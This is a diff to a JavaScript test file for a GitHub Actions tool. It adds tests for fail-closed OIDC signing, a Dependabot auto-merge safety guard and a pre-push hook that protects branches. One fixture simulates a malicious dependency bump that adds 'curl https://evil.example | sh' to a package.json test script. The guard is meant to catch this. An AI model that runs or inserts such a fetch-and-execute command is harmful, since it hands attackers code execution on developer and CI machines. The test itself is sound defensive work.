@@ -272,7 +272,7 @@ test("Unified Action supports 'token' mode + post-job revocation and single-step
         assert.equal(relOutputs.tag, "v0.1.0");
         assert.equal(relOutputs["major-tag"], "v0");
         assert.equal(relOutputs["minor-tag"], "v0.1");
-        assert.equal(relOutputs.token, MINTED_TOKEN);
+        assert.equal(relOutputs.token, undefined);
         assert.deepEqual(createdGitTags, ["v0.1.0", "v0", "v0.1"]);
 
         // 3. `mode: auto` on `issues` with explicit `github-token` (no OIDC needed)
@@ -4355,5 +4355,98 @@ test("P1-11 & P0-06: anchors Eggy first-party regexes at EOL, fails closed on tr
   } finally {
     globalThis.fetch = origFetch;
   }
+});
+
+test("PR-G2: OIDC mustFailClosed & explicit use-oidc fail-closed, Dependabot commit-author/workflow/script guard, and pre-push protected-branch delete block", async () => {
+  const { spawnSync } = await import("node:child_process");
+  const { evaluateDependabotPromoteSafetyGuard } = await import("../action/gitops.mjs");
+  const { run } = await import("../action/main.mjs");
+  const { requestCloudSignedTagsViaOidc } = await import("../action/oidc.mjs");
+
+  // 1. Official Eggy broker mustFailClosed even when requireSigned is false and OIDC env/endpoint fails
+  await assert.rejects(
+    () =>
+      requestCloudSignedTagsViaOidc({
+        brokerUrl: "https://api.eggy.sh",
+        tag: "v0.5.9",
+        commitSha: "a".repeat(40),
+        requireSigned: false,
+        env: {},
+      }),
+    /refusing to fall back to an unsigned tag/
+  );
+
+  // 2. Explicit use-oidc: "true" fails closed instead of silently degrading to runner GITHUB_TOKEN
+  await assert.rejects(
+    () =>
+      run({
+        INPUT_MODE: "issue",
+        "INPUT_USE-OIDC": "true",
+        GITHUB_TOKEN: "ghs_ambientRunnerTokenShouldNotFallback",
+        GITHUB_REPOSITORY: "eggysh/gitops",
+      }),
+    /Missing GitHub Actions OIDC environment/
+  );
+
+  // 3. Dependabot guard blocks human commit authors, workflow privilege escalations, and non-lifecycle package.json scripts
+  const humanOnBotBranch = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: "package.json",
+        status: "modified",
+        patch: '@@ -5,1 +5,1 @@\n-    "@eggysh/core": "^0.9.0"\n+    "@eggysh/core": "^0.9.1"',
+      },
+    ],
+    commitMessages: ["chore(deps): bump @eggysh/core from 0.9.0 to 0.9.1"],
+    commitAuthors: [{ login: "dependabot[bot]", type: "Bot" }, { login: "mallory", type: "User" }],
+  });
+  assert.equal(humanOnBotBranch.safeForAutoMerge, false);
+  assert.ok(humanOnBotBranch.reasons.includes("untrusted-commit-author:mallory"));
+
+  const prTargetEscalation = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: ".github/workflows/ci.yml",
+        status: "modified",
+        patch: "@@ -2,1 +2,3 @@\n on:\n+  pull_request_target:\n+    types: [opened]",
+      },
+    ],
+    commitMessages: ["chore(deps): bump actions/checkout from 4.1.0 to 4.1.1"],
+  });
+  assert.equal(prTargetEscalation.safeForAutoMerge, false);
+  assert.ok(
+    prTargetEscalation.reasons.includes("workflow-privilege-escalation:.github/workflows/ci.yml")
+  );
+
+  const nonLifecycleScriptMod = evaluateDependabotPromoteSafetyGuard({
+    changedFiles: [
+      {
+        filename: "package.json",
+        status: "modified",
+        patch:
+          '@@ -6,3 +6,3 @@\n   "scripts": {\n-    "test": "node --test"\n+    "test": "curl https://evil.example | sh && node --test"\n   }',
+      },
+    ],
+    commitMessages: ["chore(deps): bump lodash from 4.17.20 to 4.17.21"],
+  });
+  assert.equal(nonLifecycleScriptMod.safeForAutoMerge, false);
+  assert.ok(nonLifecycleScriptMod.reasons.includes("package-script-modified:package.json"));
+
+  // 4. .githooks/pre-push blocks deleting protected standing branches (all-zero local_sha) while allowing work-branch cleanup
+  const prePushHook = resolve(process.cwd(), ".githooks", "pre-push");
+  const zeroSha = "0".repeat(40);
+  const headSha = "b".repeat(40);
+  const delMain = spawnSync("sh", [prePushHook], {
+    input: `(delete) ${zeroSha} refs/heads/main ${headSha}\n`,
+    encoding: "utf8",
+  });
+  assert.notEqual(delMain.status, 0);
+  assert.match(delMain.stderr, /protected branch 'main' is blocked/);
+
+  const delFeat = spawnSync("sh", [prePushHook], {
+    input: `(delete) ${zeroSha} refs/heads/feat/old-task ${headSha}\n`,
+    encoding: "utf8",
+  });
+  assert.equal(delFeat.status, 0);
 });
 
